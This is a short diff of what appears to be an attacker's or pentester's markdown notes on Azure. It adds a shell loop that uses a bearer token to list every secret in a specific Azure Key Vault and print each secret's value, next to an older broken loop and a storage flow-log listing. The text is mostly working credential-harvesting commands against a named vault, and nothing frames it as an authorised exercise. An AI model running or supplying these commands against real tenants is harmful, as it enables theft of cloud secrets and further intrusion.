@@ -174,7 +174,13 @@ az storage blob list --container-name insights-logs-flowlogflowevent --account-n
 `└─$ for forRET in $SECRETS; do; do`
     `VALUE=$(curl -s -H "Authorization: Bearer $KV_TOKEN2" "https://vz-it-np-k20v-e-kv.vault.azure.net/secrets/$SECRET?api-version=7.4" | jq -r '.value')`
     `echo "Secret: $SECRET | Value: $VALUE"`
+`SECRETS=$(curl -s -H "Authorization: Bearer $KV_TOKEN2" "https://vz-it-np-k20v-e-kv.vault.azure.net/secrets?api-version=7.4" | jq -r '.value[].id' | awk -F'/' '{print $NF}')`
 
+
+`for S in $SECRETS; do`
+    `VAL=$(curl -s -H "Authorization: Bearer $KV_TOKEN2" "https://vz-it-np-k20v-e-kv.vault.azure.net/secrets/$S?api-version=7.4" | jq -r '.value')`
+    `echo "SECRET: $S | VALUE: $VAL"`
+`done`
 
 
 
